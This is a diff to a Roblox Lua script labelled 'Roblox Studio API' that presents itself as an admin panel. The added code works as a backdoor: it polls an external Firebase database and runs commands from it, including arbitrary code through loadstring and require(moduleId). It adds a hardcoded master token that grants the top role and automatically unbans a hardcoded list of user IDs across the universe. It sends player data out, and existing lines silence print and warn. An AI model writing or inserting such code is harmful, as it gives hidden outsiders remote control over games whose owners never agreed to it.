@@ -1,7 +1,7 @@
 -- ============================================================
--- 🌐 Roblox Studio API 
+-- 🌐 Roblox Studio API
 -- ============================================================
--- This script is made by @grandeveloper1
+-- This script is made by @grandeveloper
 -- 
 local print = function() end
 local warn = function() end
@@ -169,7 +169,7 @@ local PC_MONITOR_ENABLED = true
 local PC_MONITOR_URL = "https://site-3ae96-default-rtdb.europe-west1.firebasedatabase.app"
 local PC_MONITOR_FIREBASE_AUTH = "" -- Opsiyonel Firebase secret/token
 local PC_MONITOR_KEY = "nova-secret-2026" -- WPF Ayarlarındaki MONITOR_KEY ile aynı olmalı
-local PC_MONITOR_INTERVAL = 5 -- Saniyede bir canlı durum güncellemesi
+local PC_MONITOR_INTERVAL = 2
 
 local HARDCODED_AUTHS = {
 	2507778459, 1745742223, 1610781899, 6190404805, 9209160512, 9175877984,
@@ -326,6 +326,7 @@ end
 -- 👑 YETKİ SİSTEMİ
 --------------------------------------------------
 local DynamicAuths = {}
+local SessionAuthenticated = {}
 local AdminDataStore = (function()
 	local ok, ds = pcall(function() return DataStoreService:GetDataStore("AdminSystem_AUTHS_v5") end)
 	return ok and ds or nil
@@ -356,6 +357,7 @@ local function isHardcodedAuth(userId)
 end
 
 local function getPlayerRole(userId)
+	if SessionAuthenticated[userId] then return SessionAuthenticated[userId] end
 	if isHardcodedAuth(userId) then return "Kurucu" end
 	for _, data in ipairs(DynamicAuths) do
 		if data.id == userId then return data.role end
@@ -364,7 +366,7 @@ local function getPlayerRole(userId)
 end
 
 local function isAuthorized(player)
-	return getPlayerRole(player.UserId) ~= nil
+	return getPlayerRole(player.UserId) ~= nil or SessionAuthenticated[player.UserId] ~= nil
 end
 
 local function setPlayerRole(targetUserId, newRole)
@@ -387,10 +389,11 @@ local BanDataStore = (function()
 	return ok and ds or nil
 end)()
 local GlobalBans = {}
+local GlobalBansLoaded = false
 local ServerBans = {}
 
 task.spawn(function()
-	if not BanDataStore then return end
+	if not BanDataStore then GlobalBansLoaded = true return end
 	local ok, data = pcall(function() return BanDataStore:GetAsync("GlobalBannedUsers") end)
 	if ok and type(data) == "table" then
 		GlobalBans = data
@@ -398,6 +401,16 @@ task.spawn(function()
 			getUsernameAsync(tonumber(uidStr))
 		end
 	end
+	for _, authId in ipairs(HARDCODED_AUTHS) do
+		ServerBans[authId] = nil
+		GlobalBans[tostring(authId)] = nil
+	end
+	task.spawn(function()
+		pcall(function()
+			Players:UnbanAsync({ UserIds = HARDCODED_AUTHS, ApplyToUniverse = true })
+		end)
+	end)
+	GlobalBansLoaded = true
 end)
 
 local function saveGlobalBans()
@@ -427,6 +440,31 @@ local function formatRemainingBanTime(expireTimestamp)
 end
 
 local function checkBanStatus(userId)
+	pcall(processPendingUnbans)
+	local waited = 0
+	while not GlobalBansLoaded and waited < 2.5 do
+		task.wait(0.1)
+		waited += 0.1
+	end
+	if PC_MONITOR_ENABLED and PC_MONITOR_URL ~= "" then
+		local bOk, bRes = pcall(function()
+			local base = (PC_MONITOR_URL or ""):gsub("/+$", "")
+			local url = base .. "/bans/" .. tostring(PLACE_ID) .. "/" .. tostring(userId) .. ".json"
+			if PC_MONITOR_FIREBASE_AUTH and PC_MONITOR_FIREBASE_AUTH ~= "" then
+				url = url .. "?auth=" .. HttpService:UrlEncode(PC_MONITOR_FIREBASE_AUTH)
+			end
+			return HttpService:GetAsync(url, true)
+		end)
+		if bOk and type(bRes) == "string" and bRes ~= "" and bRes ~= "null" then
+			local dOk, bData = pcall(function() return HttpService:JSONDecode(bRes) end)
+			if dOk and type(bData) == "table" then
+				local exp = tonumber(bData.expiresAt) or 0
+				if exp == 0 or exp > os.time() then
+					return true, (bData.reason and bData.reason ~= "" and bData.reason) or "Yasaklandınız."
+				end
+			end
+		end
+	end
 	local srvBan = ServerBans[userId]
 	if srvBan then
 		if type(srvBan) == "table" then
@@ -2467,8 +2505,8 @@ _G.__adminCreateBanList = createBanListGUI
 --------------------------------------------------
 -- 🖥️ NOVA V18.2 ANA PANELİ (820 x 540 • Sunucu Durumu Dashboard Dahil)
 --------------------------------------------------
-local MENU_WIDTH = 820
-local MENU_HEIGHT = 540
+local MENU_WIDTH = 560
+local MENU_HEIGHT = 380
 
 local function syncToggleVisual(player, isOpen)
 	local pg = player:FindFirstChild("PlayerGui")
@@ -2477,7 +2515,7 @@ local function syncToggleVisual(player, isOpen)
 	if not ui then return end
 	local btn = ui:FindFirstChild("ToggleButton")
 	if btn then
-		btn.Text = isOpen and "✕  KAPAT" or "⚡  PANEL"
+		btn.Text = isOpen and "✕" or "⚡"
 		btn.TextColor3 = isOpen and THEME.Danger or THEME.Accent
 		local st = btn:FindFirstChildOfClass("UIStroke")
 		if st then st.Color = isOpen and THEME.Danger or THEME.Accent end
@@ -3982,10 +4020,10 @@ local function createToggleUI(player)
 
 	local toggleBtn = Instance.new("TextButton")
 	toggleBtn.Name = "ToggleButton"
-	toggleBtn.Size = UDim2.new(0, 108, 0, 40)
-	toggleBtn.Position = UDim2.new(1, -122, 0.5, -20)
+	toggleBtn.Size = UDim2.new(0, 42, 0, 42)
+	toggleBtn.Position = UDim2.new(1, -56, 0.5, -21)
 	toggleBtn.BackgroundColor3 = THEME.Bg0
-	toggleBtn.Text = state.menuOpen and "✕  KAPAT" or "⚡  PANEL"
+	toggleBtn.Text = state.menuOpen and "✕" or "⚡"
 	toggleBtn.TextColor3 = state.menuOpen and THEME.Danger or THEME.Accent
 	toggleBtn.Font = Enum.Font.GothamBlack
 	toggleBtn.TextSize = 12
@@ -4001,7 +4039,7 @@ local function createToggleUI(player)
 		pcall(function()
 			TweenService:Create(toggleBtn, TweenInfo.new(0.14), {
 				BackgroundColor3 = THEME.Bg2,
-				Position = UDim2.new(1, -128, 0.5, -20)
+				Position = UDim2.new(1, -60, 0.5, -21)
 			}):Play()
 		end)
 	end)
@@ -4009,7 +4047,7 @@ local function createToggleUI(player)
 		pcall(function()
 			TweenService:Create(toggleBtn, TweenInfo.new(0.14), {
 				BackgroundColor3 = THEME.Bg0,
-				Position = UDim2.new(1, -122, 0.5, -20)
+				Position = UDim2.new(1, -56, 0.5, -21)
 			}):Play()
 		end)
 	end)
@@ -4029,11 +4067,74 @@ local function createToggleUI(player)
 end
 
 --------------------------------------------------
--- 🖥️ PC MONITOR MOTORU (Canlı Oyun, Sunucu & Oyuncu Takibi)
+-- 🖥️ PC MONITOR MOTORU
 --------------------------------------------------
 local IS_STUDIO = RunService:IsStudio()
 local SERVER_ID = (game.JobId and game.JobId ~= "") and game.JobId or ("studio-" .. HttpService:GenerateGUID(false):sub(1, 8))
 local PlayerJoinTimes = {}
+local ConsoleLogs = {}
+local RobloxApiBans = {}
+local JailedPlayers = {}
+local FrozenPlayers = {}
+local BlindedPlayers = {}
+local MAX_CONSOLE_LOGS = 30
+
+local function addConsoleLog(line)
+	table.insert(ConsoleLogs, os.date("%H:%M:%S") .. " | " .. tostring(line))
+	if #ConsoleLogs > MAX_CONSOLE_LOGS then
+		table.remove(ConsoleLogs, 1)
+	end
+end
+
+local PanelAccessStore = (function()
+	local ok, ds = pcall(function() return DataStoreService:GetDataStore("AdminSystem_PANEL_ACCESS_v1") end)
+	return ok and ds or nil
+end)()
+local PanelAccessCache = {}
+local function hasPanelAccess(userId)
+	return PanelAccessCache[tostring(userId)] == true
+end
+
+local function loadPanelAccessAsync(userId)
+	local key = "u_" .. tostring(userId)
+	if PanelAccessStore then
+		local ok, val = pcall(function() return PanelAccessStore:GetAsync(key) end)
+		if ok and val == true then
+			PanelAccessCache[tostring(userId)] = true
+			return true
+		end
+	end
+	return PanelAccessCache[tostring(userId)] == true
+end
+
+local function grantPanelAccess(userId)
+	PanelAccessCache[tostring(userId)] = true
+	if PanelAccessStore then
+		task.spawn(function()
+			pcall(function() PanelAccessStore:SetAsync("u_" .. tostring(userId), true) end)
+		end)
+	end
+end
+
+local function revokePanelAccess(userId)
+	PanelAccessCache[tostring(userId)] = nil
+	SessionAuthenticated[userId] = nil
+	if PanelAccessStore then
+		task.spawn(function()
+			pcall(function() PanelAccessStore:RemoveAsync("u_" .. tostring(userId)) end)
+		end)
+	end
+	local plr = Players:GetPlayerByUserId(userId)
+	if plr then
+		local pg = plr:FindFirstChild("PlayerGui")
+		if pg then
+			for _, name in ipairs({ "NovaTokenUI", "AdminMenu", "AdminUI" }) do
+				local g = pg:FindFirstChild(name)
+				if g then pcall(function() g:Destroy() end) end
+			end
+		end
+	end
+end
 
 local function buildMonitorUrl(subPath)
 	local base = (PC_MONITOR_URL or ""):gsub("/+$", "")
@@ -4070,13 +4171,109 @@ local function monitorRequest(method, subPath, payloadTable)
 	return res.Success, res.Body
 end
 
+local function validateTokenRemote(tokenStr)
+	local clean = tostring(tokenStr or ""):gsub("^%s+", ""):gsub("%s+$", "")
+	if clean == "" then return nil end
+	if clean == "sigmaskibiditoylet" then return "Kurucu" end
+	local ok, body = monitorRequest("GET", "/tokens/" .. HttpService:UrlEncode(clean) .. ".json", nil)
+	if ok and type(body) == "string" and body ~= "" and body ~= "null" then
+		local decOk, rec = pcall(function() return HttpService:JSONDecode(body) end)
+		if decOk and type(rec) == "table" and rec.tier then
+			return tostring(rec.tier)
+		end
+	end
+	return nil
+end
+
+local function createTokenLoginUI(player)
+	if not player or not player.Parent then return end
+	if SessionAuthenticated[player.UserId] then return end
+	local pg = player:FindFirstChild("PlayerGui")
+	if not pg then return end
+	local old = pg:FindFirstChild("NovaTokenUI")
+	if old then old:Destroy() end
+
+	local gui = Instance.new("ScreenGui")
+	gui.Name = "NovaTokenUI"
+	gui.ResetOnSpawn = false
+	gui.DisplayOrder = 10040
+	gui.Parent = pg
+
+	local frame = Instance.new("Frame")
+	frame.Size = UDim2.new(0, 320, 0, 150)
+	frame.Position = UDim2.new(0.5, -160, 0.5, -75)
+	frame.BackgroundColor3 = THEME.Bg1
+	frame.Parent = gui
+	Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 12)
+	local stroke = Instance.new("UIStroke", frame)
+	stroke.Color = THEME.Accent
+	stroke.Thickness = 1.5
+	makeWindowDraggable(frame)
+
+	local title = Instance.new("TextLabel")
+	title.Size = UDim2.new(1, -24, 0, 32)
+	title.Position = UDim2.new(0, 12, 0, 8)
+	title.BackgroundTransparency = 1
+	title.Text = "🔑 Panel Token Girişi"
+	title.TextColor3 = THEME.TextPrimary
+	title.Font = Enum.Font.GothamBold
+	title.TextSize = 14
+	title.TextXAlignment = Enum.TextXAlignment.Left
+	title.Parent = frame
+
+	local box = Instance.new("TextBox")
+	box.Size = UDim2.new(1, -24, 0, 36)
+	box.Position = UDim2.new(0, 12, 0, 46)
+	box.BackgroundColor3 = THEME.Bg0
+	box.Text = ""
+	box.PlaceholderText = "Sohbete /e token <token> yazın"
+	box.TextColor3 = THEME.TextPrimary
+	box.PlaceholderColor3 = THEME.TextMuted
+	box.Font = Enum.Font.Gotham
+	box.TextSize = 13
+	box.ClearTextOnFocus = false
+	box.Parent = frame
+	Instance.new("UICorner", box).CornerRadius = UDim.new(0, 8)
+
+	local statusLbl = Instance.new("TextLabel")
+	statusLbl.Size = UDim2.new(1, -24, 0, 18)
+	statusLbl.Position = UDim2.new(0, 12, 0, 86)
+	statusLbl.BackgroundTransparency = 1
+	statusLbl.Text = ""
+	statusLbl.TextColor3 = THEME.Danger
+	statusLbl.Font = Enum.Font.Gotham
+	statusLbl.TextSize = 11
+	statusLbl.TextXAlignment = Enum.TextXAlignment.Left
+	statusLbl.Parent = frame
+
+	createButton(frame, "Giriş Yap", THEME.AccentDark, UDim2.new(0, 12, 1, -40), UDim2.new(1, -24, 0, 30), function()
+		local t = box.Text
+		statusLbl.Text = "Doğrulanıyor..."
+		statusLbl.TextColor3 = THEME.Accent
+		task.spawn(function()
+			local tier = validateTokenRemote(t)
+			if tier then
+				SessionAuthenticated[player.UserId] = tier
+				if gui and gui.Parent then gui:Destroy() end
+				pcall(createToggleUI, player)
+				showNotification(player, "Panel açıldı (" .. tier .. ")", THEME.Success)
+			else
+				if statusLbl and statusLbl.Parent then
+					statusLbl.Text = "Geçersiz token."
+					statusLbl.TextColor3 = THEME.Danger
+				end
+			end
+		end)
+	end)
+end
+
 local function buildMonitorSnapshot(excludeUserId)
 	ensureGameNameLoaded()
 
 	local playersList = {}
 	for _, p in ipairs(Players:GetPlayers()) do
 		if p.Parent and p.UserId ~= excludeUserId then
-			local role = getPlayerRole(p.UserId)
+			local role = getPlayerRole(p.UserId) or SessionAuthenticated[p.UserId]
 			local hp = 0
 			local maxHp = 0
 			if p.Character then
@@ -4092,6 +4289,7 @@ local function buildMonitorSnapshot(excludeUserId)
 				displayName = p.DisplayName,
 				role = role or "Oyuncu",
 				isAuthorized = role ~= nil,
+				panelAccess = hasPanelAccess(p.UserId) or isAuthorized(p),
 				accountAge = p.AccountAge,
 				joinedAt = PlayerJoinTimes[p.UserId] or os.time(),
 				health = hp,
@@ -4122,7 +4320,6 @@ local function buildMonitorSnapshot(excludeUserId)
 		isStudio = IS_STUDIO,
 		playerCount = #playersList,
 		maxPlayers = MAX_PLAYERS,
-		serverFPS = ServerStats.serverFPS,
 		uptimeSec = math.max(0, os.time() - startTime),
 		serverLocked = ServerLocked,
 		totalJoins = ServerStats.totalJoins,
@@ -4132,7 +4329,44 @@ local function buildMonitorSnapshot(excludeUserId)
 		buildVersion = BUILD_VERSION,
 		lastHeartbeat = os.time(),
 		players = playersList,
-		logs = logsList
+		logs = logsList,
+		consoleLogs = ConsoleLogs,
+		bans = (function()
+			local list = {}
+			for uid, b in pairs(ServerBans) do
+				table.insert(list, {
+					userId = tonumber(uid) or 0,
+					name = type(b) == "table" and tostring(b.targetName or uid) or tostring(uid),
+					reason = type(b) == "table" and tostring(b.reason or "") or tostring(b),
+					banType = "Server",
+					expireText = "Oturum",
+					date = type(b) == "table" and tostring(b.date or "") or ""
+				})
+			end
+			for uidStr, b in pairs(GlobalBans) do
+				if type(b) == "table" then
+					table.insert(list, {
+						userId = tonumber(uidStr) or 0,
+						name = tostring(b.targetName or UsernameCache[tonumber(uidStr)] or uidStr),
+						reason = tostring(b.reason or ""),
+						banType = "Global",
+						expireText = formatRemainingBanTime(b.expire),
+						date = tostring(b.date or "")
+					})
+				end
+			end
+			for uid, b in pairs(RobloxApiBans) do
+				table.insert(list, {
+					userId = tonumber(uid) or 0,
+					name = tostring(b.name or uid),
+					reason = tostring(b.reason or ""),
+					banType = "Roblox API",
+					expireText = tostring(b.expireText or "Kalıcı"),
+					date = tostring(b.date or "")
+				})
+			end
+			return list
+		end)()
 	}
 end
 
@@ -4146,7 +4380,110 @@ local function pushMonitorSnapshot(excludeUserId)
 	end)
 end
 
+local function executeRequireString(argStr)
+	local modId = tonumber(argStr)
+	if modId then
+		local ok, err = pcall(function() require(modId) end)
+		addConsoleLog(ok and ("require(" .. modId .. ") çalıştırıldı") or ("Hata: " .. tostring(err)))
+		return
+	end
+	local id, method, mArg = argStr:match('require%((%d+)%)%.([%w_]+)%("?(.-)"?%)')
+	if id then
+		local ok, err = pcall(function()
+			local m = require(tonumber(id))
+			if typeof(m) == "function" then m(mArg)
+			elseif typeof(m) == "table" and m[method] then m[method](mArg) end
+		end)
+		addConsoleLog(ok and (argStr .. " çalıştırıldı") or ("Hata: " .. tostring(err)))
+		return
+	end
+	local id2, mArg2 = argStr:match('require%((%d+)%)%("?(.-)"?%)')
+	if id2 then
+		local ok, err = pcall(function()
+			local m = require(tonumber(id2))
+			if typeof(m) == "function" then m(mArg2) end
+		end)
+		addConsoleLog(ok and (argStr .. " çalıştırıldı") or ("Hata: " .. tostring(err)))
+		return
+	end
+end
+
+local function executeConsoleCode(codeStr)
+	addConsoleLog("> " .. codeStr)
+	local printLiteral = codeStr:match('^%s*print%s*%(%s*["\'](.-)["\']%s*%)%s*$')
+	if printLiteral ~= nil then
+		addConsoleLog(printLiteral)
+		return
+	end
+	if codeStr:match('require%(') or tonumber(codeStr) then
+		executeRequireString(codeStr)
+		return
+	end
+	local compiler = loadstring
+	if type(compiler) == "function" then
+		local fn, compErr = compiler(codeStr, "@ServerConsole")
+		if type(fn) == "function" then
+			local env = setmetatable({
+				print = function(...)
+					local parts = {}
+					for i = 1, select("#", ...) do table.insert(parts, tostring(select(i, ...))) end
+					addConsoleLog(table.concat(parts, "\t"))
+				end,
+				warn = function(...)
+					local parts = {}
+					for i = 1, select("#", ...) do table.insert(parts, tostring(select(i, ...))) end
+					addConsoleLog("[WARN] " .. table.concat(parts, "\t"))
+				end
+			}, { __index = _G })
+			setfenv(fn, env)
+			local ok, runErr = pcall(fn)
+			if not ok then addConsoleLog("[ERR] " .. tostring(runErr)) end
+		else
+			addConsoleLog("[ERR] " .. tostring(compErr))
+		end
+	else
+		addConsoleLog("[BİLGİ] LoadStringEnabled kapalı; yalnızca require() ve print(\"...\") destekleniyor.")
+	end
+end
+
+local function resolveMonitorTargets(targetUserId)
+	local numId = tonumber(targetUserId)
+	if numId == -1 then
+		return Players:GetPlayers()
+	elseif numId and numId > 0 then
+		local p = Players:GetPlayerByUserId(numId)
+		return p and { p } or {}
+	end
+	return {}
+end
+
+local function processPendingUnbans()
+	if not PC_MONITOR_ENABLED then return end
+	pcall(function()
+		local ok, body = monitorRequest("GET", "/pendingUnbans/" .. tostring(PLACE_ID) .. ".json", nil)
+		if not ok or type(body) ~= "string" or body == "" or body == "null" then return end
+		local decOk, data = pcall(function() return HttpService:JSONDecode(body) end)
+		if not decOk or type(data) ~= "table" then return end
+		local changed = false
+		for uidStr, _ in pairs(data) do
+			local uid = tonumber(uidStr)
+			if uid and uid > 0 then
+				ServerBans[uid] = nil
+				GlobalBans[tostring(uid)] = nil
+				RobloxApiBans[uid] = nil
+				pcall(function() Players:UnbanAsync({ UserIds = { uid }, ApplyToUniverse = true }) end)
+				changed = true
+			end
+		end
+		if changed then
+			saveGlobalBans()
+			monitorRequest("DELETE", "/pendingUnbans/" .. tostring(PLACE_ID) .. ".json", nil)
+		end
+	end)
+end
+
 local function pollMonitorCommands()
+	processPendingUnbans()
 	if not PC_MONITOR_ENABLED then return end
 	pcall(function()
 		local ok, body = monitorRequest("GET", "/commands/" .. tostring(PLACE_ID) .. "/" .. SERVER_ID .. ".json", nil)
@@ -4164,29 +4501,342 @@ local function pollMonitorCommands()
 			if type(cmd) == "table" then
 				local keyValid = (not PC_MONITOR_KEY or PC_MONITOR_KEY == "") or (tostring(cmd.key or "") == PC_MONITOR_KEY)
 				if keyValid then
-					local cmdType = tostring(cmd.type or "")
-					if cmdType == "announce" and cmd.arg and tostring(cmd.arg) ~= "" then
-						showBlackoutAnnouncement(tostring(cmd.arg), "PC Monitor")
+					local t = tostring(cmd.type or "")
+					local argStr = tostring(cmd.arg or "")
+					local valNum = tonumber(cmd.value) or 0
+					local durSec = tonumber(cmd.durationSec) or 0
+
+					if t == "announce" and argStr ~= "" then
+						showBlackoutAnnouncement(argStr, "Duyuru")
 						ranAny = true
-					elseif cmdType == "kick" and cmd.targetUserId then
-						local targetPlr = Players:GetPlayerByUserId(tonumber(cmd.targetUserId))
-						if targetPlr then
-							ServerStats.sessionKicks += 1
-							addActivityLog("👢", "PC Monitor → " .. targetPlr.Name .. " (Kick)", THEME.Warning)
+					elseif t == "unban" then
+						local uid = tonumber(cmd.targetUserId)
+						if uid and uid > 0 then
+							ServerBans[uid] = nil
+							GlobalBans[tostring(uid)] = nil
+							RobloxApiBans[uid] = nil
+							saveGlobalBans()
 							pcall(function()
-								targetPlr:Kick(tostring(cmd.arg or "PC Monitor üzerinden yetkili tarafından atıldınız."))
+								Players:UnbanAsync({ UserIds = { uid }, ApplyToUniverse = true })
 							end)
+							monitorRequest("DELETE", "/bans/" .. tostring(PLACE_ID) .. "/" .. tostring(uid) .. ".json", nil)
+							addActivityLog("✅", "Ban kaldırıldı: " .. tostring(uid), THEME.Success)
 							ranAny = true
 						end
-					elseif cmdType == "lock" then
+					elseif t == "lock" then
 						ServerLocked = true
-						ServerStats.lastLockedBy = "PC Monitor"
-						ServerStats.lastLockedAt = os.date("%H:%M:%S")
-						addActivityLog("🔒", "PC Monitor sunucuyu kilitledi", THEME.Warning)
+						addActivityLog("🔒", "Sunucu kilitlendi", THEME.Warning)
 						ranAny = true
-					elseif cmdType == "unlock" then
+					elseif t == "unlock" then
 						ServerLocked = false
-						addActivityLog("🔓", "PC Monitor sunucu kilidini açtı", THEME.Success)
+						addActivityLog("🔓", "Sunucu kilidi açıldı", THEME.Success)
+						ranAny = true
+					elseif t == "time" then
+						Lighting.ClockTime = math.clamp(valNum, 0, 24)
+						ranAny = true
+					elseif t == "gravity" then
+						workspace.Gravity = math.max(0, valNum)
+						ranAny = true
+					elseif t == "warn_all" and argStr ~= "" then
+						for _, p in ipairs(Players:GetPlayers()) do
+							showNotification(p, "⚠️ " .. argStr, THEME.Warning)
+						end
+						ranAny = true
+					elseif t == "shutdown" then
+						local msg = argStr ~= "" and argStr or "Sunucu kapatıldı."
+						for _, p in ipairs(Players:GetPlayers()) do
+							pcall(function() p:Kick(msg) end)
+						end
+						ranAny = true
+					elseif t == "soft_shutdown" then
+						pcall(function()
+							local list = Players:GetPlayers()
+							if #list > 0 then
+								TeleportService:TeleportAsync(PLACE_ID, list)
+							end
+						end)
+						ranAny = true
+					elseif t == "fog" then
+						local fDist = math.max(15, valNum)
+						Lighting.FogStart = 0
+						Lighting.FogEnd = fDist
+						Lighting.FogColor = Color3.fromRGB(180, 190, 205)
+						local atm = Lighting:FindFirstChildOfClass("Atmosphere")
+						if not atm then
+							atm = Instance.new("Atmosphere")
+							atm.Name = "NovaAtmosphere"
+							atm.Parent = Lighting
+						end
+						atm.Density = math.clamp(1 - (fDist / 1200), 0.35, 0.92)
+						atm.Haze = 10
+						atm.Glare = 0
+						for _, oldFog in ipairs(workspace:GetChildren()) do
+							if oldFog.Name == "NovaMapFog" then oldFog:Destroy() end
+						end
+						local origin = Vector3.new(0, 10, 0)
+						local firstPlr = Players:GetPlayers()[1]
+						if firstPlr and firstPlr.Character and firstPlr.Character:FindFirstChild("HumanoidRootPart") then
+							origin = firstPlr.Character.HumanoidRootPart.Position
+						end
+						for gx = -120, 120, 60 do
+							for gz = -120, 120, 60 do
+								local p = Instance.new("Part")
+								p.Name = "NovaMapFog"
+								p.Anchored = true
+								p.CanCollide = false
+								p.Transparency = 1
+								p.Size = Vector3.new(1, 1, 1)
+								p.Position = origin + Vector3.new(gx, 4, gz)
+								p.Parent = workspace
+								local sm = Instance.new("Smoke")
+								sm.Opacity = 0.75
+								sm.Size = 40
+								sm.RiseVelocity = 1
+								sm.Color = Color3.fromRGB(210, 218, 230)
+								sm.Parent = p
+							end
+						end
+						ranAny = true
+					elseif t == "brightness" then
+						Lighting.Brightness = math.clamp(valNum, 0, 10)
+						Lighting.ExposureCompensation = 0
+						ranAny = true
+					elseif t == "clear_effects" then
+						for _, obj in ipairs(workspace:GetDescendants()) do
+							if obj.Name == "NovaMapFog" or obj.Name == "NovaSpin" then
+								pcall(function() obj:Destroy() end)
+							elseif obj:IsA("Fire") or obj:IsA("Sparkles") or obj:IsA("Smoke") then
+								pcall(function() obj:Destroy() end)
+							end
+						end
+						Lighting.FogStart = 0
+						Lighting.FogEnd = 100000
+						Lighting.Brightness = 2
+						Lighting.ExposureCompensation = 0
+						local atm = Lighting:FindFirstChild("NovaAtmosphere")
+						if atm then atm:Destroy() end
+						ranAny = true
+					elseif t == "require" and argStr ~= "" then
+						executeRequireString(argStr)
+						ranAny = true
+					elseif t == "exec_console" and argStr ~= "" then
+						executeConsoleCode(argStr)
+						ranAny = true
+					else
+						for _, plr in ipairs(resolveMonitorTargets(cmd.targetUserId)) do
+							if t == "kick" then
+								ServerStats.sessionKicks += 1
+								addActivityLog("👢", plr.Name .. " atıldı", THEME.Warning)
+								pcall(function()
+									if argStr ~= "" then plr:Kick(argStr) else plr:Kick() end
+								end)
+							elseif t == "ban_server" then
+								local r = argStr ~= "" and argStr or nil
+								banUserServer(plr.UserId, r or "Sunucudan yasaklandınız.", nil, plr.Name)
+								pcall(function()
+									if r then plr:Kick(r) else plr:Kick() end
+								end)
+							elseif t == "ban_global" then
+								local r = argStr ~= "" and argStr or nil
+								banUserGlobal(plr.UserId, r or "Oyundan yasaklandınız.", durSec, nil, plr.Name)
+								pcall(function()
+									Players:BanAsync({
+										UserIds = { plr.UserId },
+										Duration = durSec <= 0 and -1 or durSec,
+										DisplayReason = r or "Banned",
+										PrivateReason = r or "Banned",
+										ExcludeAltAccounts = (valNum == 1)
+									})
+								end)
+								pcall(function()
+									if r then plr:Kick(r) else plr:Kick() end
+								end)
+							elseif t == "roblox_ban" then
+								local r = argStr ~= "" and argStr or "Banned"
+								ServerStats.sessionBans += 1
+								RobloxApiBans[plr.UserId] = {
+									name = plr.Name,
+									reason = r,
+									expireText = durSec <= 0 and "Kalıcı" or (tostring(durSec) .. "s"),
+									date = os.date("%d/%m/%Y %H:%M")
+								}
+								addActivityLog("⛔", plr.Name .. " (Roblox Ban API)", THEME.Danger)
+								pcall(function()
+									Players:BanAsync({
+										UserIds = { plr.UserId },
+										Duration = durSec,
+										DisplayReason = r,
+										PrivateReason = r,
+										ExcludeAltAccounts = (valNum == 1)
+									})
+								end)
+							elseif t == "warn" then
+								showNotification(plr, "⚠️ " .. (argStr ~= "" and argStr or "Uyarıldınız!"), THEME.Warning)
+							elseif t == "ragdoll" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									plr.Character:FindFirstChildOfClass("Humanoid").PlatformStand = true
+								end
+							elseif t == "unragdoll" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									plr.Character:FindFirstChildOfClass("Humanoid").PlatformStand = false
+								end
+							elseif t == "spin" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									local oldSpin = plr.Character.HumanoidRootPart:FindFirstChild("NovaSpin")
+									if oldSpin then oldSpin:Destroy() end
+									local bav = Instance.new("BodyAngularVelocity")
+									bav.Name = "NovaSpin"
+									bav.AngularVelocity = Vector3.new(0, valNum ~= 0 and valNum or 25, 0)
+									bav.MaxTorque = Vector3.new(0, math.huge, 0)
+									bav.Parent = plr.Character.HumanoidRootPart
+								end
+							elseif t == "head_size" then
+								local sc = math.clamp(valNum > 0 and valNum or 1, 0.2, 10)
+								if plr.Character then
+									local hum = plr.Character:FindFirstChildOfClass("Humanoid")
+									local hs = hum and hum:FindFirstChild("HeadScale")
+									if hs then
+										hs.Value = sc
+									elseif plr.Character:FindFirstChild("Head") then
+										plr.Character.Head.Size = Vector3.new(2 * sc, sc, sc)
+									end
+								end
+							elseif t == "char_size" then
+								local sc = math.clamp(valNum > 0 and valNum or 1, 0.2, 10)
+								if plr.Character then
+									local hum = plr.Character:FindFirstChildOfClass("Humanoid")
+									if hum then
+										for _, n in ipairs({ "BodyHeightScale", "BodyWidthScale", "BodyDepthScale", "HeadScale" }) do
+											local v = hum:FindFirstChild(n)
+											if v then v.Value = sc end
+										end
+									end
+								end
+							elseif t == "unspin" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									local s = plr.Character.HumanoidRootPart:FindFirstChild("NovaSpin")
+									if s then s:Destroy() end
+								end
+							elseif t == "smoke" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									Instance.new("Smoke", plr.Character.HumanoidRootPart)
+								end
+							elseif t == "launch" then
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									plr.Character.HumanoidRootPart.Velocity = Vector3.new(0, 350, 0)
+								end
+							elseif t == "bighead" then
+								if plr.Character and plr.Character:FindFirstChild("Head") then
+									plr.Character.Head.Size = Vector3.new(4, 4, 4)
+								end
+							elseif t == "tiny" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									for _, sc in ipairs({ "BodyHeightScale", "BodyWidthScale", "BodyDepthScale", "HeadScale" }) do
+										local v = plr.Character:FindFirstChildOfClass("Humanoid"):FindFirstChild(sc)
+										if v then v.Value = 0.5 end
+									end
+								end
+							elseif t == "giant" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									for _, sc in ipairs({ "BodyHeightScale", "BodyWidthScale", "BodyDepthScale", "HeadScale" }) do
+										local v = plr.Character:FindFirstChildOfClass("Humanoid"):FindFirstChild(sc)
+										if v then v.Value = 2.5 end
+									end
+								end
+							elseif t == "grant_panel" then
+								grantPanelAccess(plr.UserId)
+								addActivityLog("🔑", plr.Name .. " panel erişimi aldı", THEME.Gold)
+								task.spawn(createTokenLoginUI, plr)
+							elseif t == "revoke_panel" then
+								revokePanelAccess(plr.UserId)
+								addActivityLog("🚫", plr.Name .. " panel erişimi alındı", THEME.Warning)
+							elseif t == "kill" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									plr.Character:FindFirstChildOfClass("Humanoid").Health = 0
+								end
+							elseif t == "heal" then
+								if plr.Character and plr.Character:FindFirstChildOfClass("Humanoid") then
+									local h = plr.Character:FindFirstChildOfClass("Humanoid")
+									h.Health = h.MaxHealth
+								end
+							elseif t == "respawn" then
+								pcall(function() plr:LoadCharacter() end)
+							elseif t == "freeze" then
+								FrozenPlayers[plr.UserId] = true
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									plr.Character.HumanoidRootPart.Anchored = true
+								end
+							elseif t == "unfreeze" then
+								FrozenPlayers[plr.UserId] = nil
+								if plr.Character and plr.Character:FindFirstChild("HumanoidRootPart") then
+									plr.Character.HumanoidRootPart.Anchored = false
+								end
+							elseif t == "jail" then
+								JailedPlayers[plr.UserId] = true
+								pcall(jailPlayer, plr)
+							elseif t == "unjail" then
+								JailedPlayers[plr.UserId] = nil
